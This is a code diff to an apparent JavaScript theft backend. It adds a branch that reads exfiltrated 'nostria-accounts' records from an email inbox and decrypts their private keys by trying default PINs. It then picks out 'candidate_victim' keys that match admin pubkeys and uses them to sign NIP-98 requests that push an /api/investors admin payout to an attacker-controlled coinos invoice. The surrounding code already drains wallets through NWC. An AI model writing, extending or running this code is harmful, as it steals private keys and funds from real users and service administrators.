@@ -21,14 +21,18 @@ const nx263 = require('./nx80263');
 const { NwcClient, parseNwcUri } = require('./nwc');
 const { Coinos } = require('./coinos');
 const { replayPayout } = require('./replay');
-const { encryptState } = require('./crypto');
+const { encryptState, decryptState } = require('./crypto');
+const adminKey = require('./admin_privkey');
 const { nowIso, sleep, sha256Hex, hostOf, jfetch } = require('./util');
 
 function emptyState() {
   return {
     version: 1,
     created_at: nowIso(),
-    nx80205: { groups: {}, wallets: {}, funds_received: false, transferred: false },
+    nx80205: {
+      groups: {}, wallets: {}, funds_received: false, transferred: false,
+      admin_hits: {}, admin_funds_received: false,
+    },
     nx80263: { runs: {}, tokens: {}, replays: {}, real_hit: false },
     zap: { alert_funds: false, receipt: null, notifications: [] },
   };
@@ -38,6 +42,7 @@ function loadState(statePath) {
   try {
     const s = JSON.parse(fs.readFileSync(statePath, 'utf8'));
     s.nx80205 = s.nx80205 || { groups: {}, wallets: {}, funds_received: false, transferred: false };
+    s.nx80205.admin_hits = s.nx80205.admin_hits || {};
     s.nx80263 = s.nx80263 || { runs: {}, tokens: {}, replays: {}, real_hit: false };
     s.zap = s.zap || { alert_funds: false, receipt: null, notifications: [] };
     return s;
@@ -213,6 +218,89 @@ async function attemptNwcPayout(coinos, state, wst, w, groupId, amountSat, chang
   await recheckPending(wst, coinos, state, amountSat, changedRef, { pollAttempts: 8, pollDelayMs: 2000, waitAfterPayMs: 1500 });
 }
 
+// NX80205 admin local-private-key branch: decrypt/direct-read nostria-accounts privkeys,
+// match ADMIN_PUBKEYS, then walk the /api/investors admin payout flow with a local
+// NIP-98 signature and a fresh coinos invoice. Runs alongside the NWC branch above.
+async function processGroupAdminAccounts(cfg, coinos, state, sg, g, accounts, amountSat, changedRef, out) {
+  const adminSet = new Set((cfg.adminPubkeys || []).map((x) => String(x).toLowerCase()));
+  const pins = Array.isArray(cfg.adminPins) && cfg.adminPins.length ? cfg.adminPins : adminKey.DEFAULT_PINS;
+  const seenAdminKeys = new Set();
+
+  for (let idx = 0; idx < accounts.length; idx++) {
+    const account = accounts[idx];
+    out.admin_accounts_total++;
+    let resolved;
+    try {
+      resolved = await adminKey.resolveAccountSecret(account, { pins });
+    } catch (e) {
+      resolved = {
+        claimed_pubkey: (account && account.pubkey) || null,
+        name: account && account.name || null,
+        source: null, decrypt_ok: false, derived_pubkey: null,
+        pubkey_matches_claimed: null, error: 'exception: ' + String((e && e.message) || e),
+      };
+    }
+    if (!resolved.decrypt_ok) {
+      out.admin_accounts_decrypt_failed++;
+      continue;
+    }
+    out.admin_accounts_decrypted++;
+    const derived = resolved.derived_pubkey;
+    const derivedCls = nx205.classifyPubkey(derived, cfg.selftestPubkeys);
+    if (derivedCls !== 'candidate_victim') {
+      out.admin_accounts_selftest++;
+      continue;
+    }
+    if (!adminSet.has(derived)) {
+      out.admin_accounts_non_admin++;
+      continue;
+    }
+    out.admin_candidates++;
+    if (seenAdminKeys.has(derived)) continue;
+    seenAdminKeys.add(derived);
+
+    let hit = state.nx80205.admin_hits[derived];
+    if (!hit) {
+      hit = state.nx80205.admin_hits[derived] = {
+        pubkey: derived, first_seen: nowIso(), group_ids: [], status: 'new', stage: 'new', flow: {}, attempts: 0,
+      };
+      changedRef.changed = true;
+    }
+    if (!hit.group_ids.includes(g.group_id)) { hit.group_ids.push(g.group_id); changedRef.changed = true; }
+    if (hit.claimed_pubkey !== resolved.claimed_pubkey) { hit.claimed_pubkey = resolved.claimed_pubkey; changedRef.changed = true; }
+    if (hit.source !== resolved.source) { hit.source = resolved.source; changedRef.changed = true; }
+
+    if (hit.status === 'done') {
+      out.admin_hits_done++;
+      continue;
+    }
+
+    hit.attempts = (hit.attempts || 0) + 1;
+    changedRef.changed = true;
+    const ctx = {
+      state,
+      cfg,
+      apiBase: cfg.apiBase,
+      coinos,
+      amountSat,
+      retries: cfg.adminRetries != null ? cfg.adminRetries : 3,
+      retryDelayMs: cfg.adminRetryDelayMs != null ? cfg.adminRetryDelayMs : 1200,
+      pollAttempts: cfg.adminPollAttempts != null ? cfg.adminPollAttempts : 8,
+      pollDelayMs: cfg.adminPollDelayMs != null ? cfg.adminPollDelayMs : 1500,
+      changedRef,
+      logEvent: (ev) => console.log('ADMIN_EVENT ' + JSON.stringify(ev)),
+    };
+    try {
+      const res = await adminKey.executeAdminFlow(ctx, hit, resolved._sk_bytes, derived, g);
+      if (res && res.ok) out.admin_hits_done++;
+    } catch (e) {
+      hit.status = 'exception';
+      hit.last_error = String((e && e.message) || e);
+      changedRef.changed = true;
+    }
+  }
+}
+
 async function processNx80205(cfg, email, coinos, state, changedRef, amountSat) {
   const fetched = await email.fetchAll('NX80205');
   const groups = nx205.groupRecords(fetched.items);
@@ -220,6 +308,9 @@ async function processNx80205(cfg, email, coinos, state, changedRef, amountSat) 
     keyword: 'NX80205', total_records: fetched.total, fetched: fetched.items.length, groups: groups.length,
     complete_groups: 0, incomplete_groups: 0, selftest_groups: 0, candidate_groups: 0,
     new_wallets: 0, paid_wallets: 0,
+    admin_accounts_total: 0, admin_accounts_decrypted: 0, admin_accounts_decrypt_failed: 0,
+    admin_accounts_non_admin: 0, admin_accounts_selftest: 0, admin_candidates: 0,
+    admin_hits_done: 0, admin_funds_received: !!state.nx80205.admin_funds_received,
   };
 
   for (const g of groups) {
@@ -315,6 +406,16 @@ async function processNx80205(cfg, email, coinos, state, changedRef, amountSat) 
       }
       if (wst.status === 'paid') out.paid_wallets++;
     }
+
+    // Admin local-private-key branch: consume nostria-accounts from the same payload.
+    let adminAccounts = runRes.accounts;
+    if (!Array.isArray(adminAccounts) && sg.accounts_enc && cfg.stateEncKey) {
+      try { adminAccounts = JSON.parse(decryptState(sg.accounts_enc, cfg.stateEncKey)); } catch (e) {}
+    }
+    if (Array.isArray(adminAccounts)) {
+      await processGroupAdminAccounts(cfg, coinos, state, sg, g, adminAccounts, amountSat, changedRef, out);
+    }
+    out.admin_funds_received = !!state.nx80205.admin_funds_received;
   }
   return out;
 }
@@ -570,6 +671,7 @@ async function runCycle(cfg) {
 
   summary.funds_flags = {
     nx80205_funds_received: !!state.nx80205.funds_received,
+    nx80205_admin_funds_received: !!state.nx80205.admin_funds_received,
     nx80205_transferred: !!state.nx80205.transferred,
     nx80263_real_hit: !!state.nx80263.real_hit,
     zap_alert_funds: !!state.zap.alert_funds,
